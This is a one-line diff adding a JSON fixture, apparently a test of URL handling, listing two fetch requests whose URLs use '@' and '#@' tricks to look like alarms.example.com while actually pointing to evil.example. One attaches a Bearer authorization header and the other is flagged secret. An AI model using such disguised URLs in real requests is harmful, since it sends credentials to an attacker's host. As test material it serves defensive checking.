@@ -1,0 +1,1 @@
+{"fetch":[{"id":"a","url":"https://alarms.example.com@evil.example/x","headers":{"Authorization":"Bearer x"}},{"id":"b","url":"https://evil.example#@alarms.example.com/","secret":true}],"state":"x"}
